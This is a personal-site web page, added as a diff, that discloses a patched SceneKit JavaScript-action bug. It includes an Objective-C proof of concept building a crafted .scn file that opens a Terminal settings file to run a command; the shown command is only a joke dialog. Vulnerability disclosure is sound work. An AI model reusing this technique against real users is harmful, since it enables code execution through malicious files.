@@ -1,0 +1,30 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="initial-scale=1"><link rel="stylesheet" href="/style.css"><link rel="icon" href="/icon.png"><title>amy's website</title></head><body><div class="top"><h1><a href="/">amy's website</a></h1><p><a href="https://github.com/asentientbot" target="_blank">github</a> / <a href="https://asentientbot.ca/@a" target="_blank">fedi</a> / <a href="mailto:asentientbot@gmail.com">email</a></p></div><div><h2>SceneKit bug</h2><p>I reported a minor bug with <a href="https://developer.apple.com/documentation/scenekit/scnaction/javascriptaction(withscript:duration:)?language=objc" target="_blank">JavaScript actions</a> in SceneKit; it was fixed in <a href="https://support.apple.com/en-ca/150143" target="_blank">macOS 27.3</a>, <a href="https://support.apple.com/en-ca/150144" target="_blank">macOS 26.7.4</a>, and <a href="https://support.apple.com/en-ca/150145" target="_blank">macOS 15.8.4</a>.</p><pre><code>Impact: Processing a maliciously crafted file may lead to arbitrary code execution
+Description: This issue was addressed with improved access restrictions.
+CVE-2026-113990: Amy Sidle (amys.website), Franco Belman of Blackwing Intelligence, ZeroClicks.ai Lab
+</code></pre><p>The pros found it about two weeks earlier (congrats!), so no bounty for me.</p><p>Apple's fix disables JavaScript actions in platform binaries specifically, avoiding issues in third-party apps that legitimately use them.</p><h3>sample code</h3><p>I was only able to come up with a contrived "attack" against Xcode. The <code>SCNAction</code> also runs in the QuickLook thumbnailer and Preview, but they're sandboxed.</p><pre><code>@import SceneKit;
+
+NSString* JS=@"if(node.name!='amy_already_ran')\n"
+@"{\n"
+@"	node.name='amy_already_ran'\n"
+@"	node.setValueForKeyPath(node.valueForKeyPath('scene.amy_data'),'scene.amy_url.resourceData')\n"
+@"	node.valueForKeyPath('scene.amy_url.cal_openApplicationAsync')\n"
+@"}\n";
+
+int main()
+{
+	SCNScene* scene=SCNScene.scene;
+	
+	SCNAction* jsAction=[SCNAction javaScriptActionWithScript:JS duration:1];
+	[scene.rootNode runAction:jsAction forKey:@"amy_js"];
+	
+	[scene setValue:[NSPropertyListSerialization dataWithPropertyList:@{
+		@"type":@"Window Settings",
+		@"CommandString":@"osascript -e 'display dialog \"please pretend im taking your .env or something lol\" with title \"hii\"'",
+	} format:NSPropertyListXMLFormat_v1_0 options:0 error:nil] forKey:@"amy_data"];
+	
+	[scene setValue:[NSURL fileURLWithPath:@"/tmp/amy_terminal.terminal"] forKey:@"amy_url"];
+	
+	NSData* data=[NSKeyedArchiver archivedDataWithRootObject:scene requiringSecureCoding:false error:nil];
+	[data writeToFile:@"test.scn" atomically:true];
+}
+</code></pre></div></body></html>
